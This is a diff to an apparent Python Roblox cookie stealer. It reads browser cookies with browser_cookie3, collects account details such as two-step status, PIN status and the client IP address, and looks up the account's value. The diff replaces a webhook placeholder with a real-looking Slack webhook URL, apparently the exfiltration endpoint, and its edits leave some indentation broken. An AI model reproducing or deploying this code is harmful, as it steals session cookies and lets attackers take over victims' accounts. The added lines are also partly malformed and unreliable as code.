@@ -1,7 +1,7 @@
 import browser_cookie3,json,requests,os,shutil,sys
 
 ##replace disshit
-webhook_url = "YA HOOK HERE"
+webhook_url = "https://hooks.slack.com/services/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"
 ##roblox cookie extraction proccess usign modile uh the fucking broswercookie
 def get_roblox_cookie():
     cookies = {}
@@ -72,7 +72,8 @@ if cookies:
 ##PIN
 
 ##MOREINFO
-        cookie = cookie_value
+
+    cookie = cookie_value
         twostep = cool_info.get('IsTwoStepToggleEnabled', False)
         account_age_in_days = cool_info.get('AccountAgeInDays', 0)
         client_ip_address = cool_info.get('ClientIpAddress', '')
@@ -82,9 +83,10 @@ if cookies:
         change_password_requires_two_step_verification = cool_info.get('ChangePasswordRequiresTwoStepVerification', False)
         change_email_requires_two_step_verification = cool_info.get('ChangeEmailRequiresTwoStepVerification', False)
         is_account_pin_enabled = cool_info.get('IsAccountPinEnabled', False)
+
 ##MOREINFO
 
-        player_api_url = f"https://www.rolimons.com/playerapi/player/{user_id}"
+      player_api_url = f"https://www.rolimons.com/playerapi/player/{user_id}"
         response = requests.get(player_api_url)
         player_data = response.json()
         rap = player_data.get('value', 'N/A')
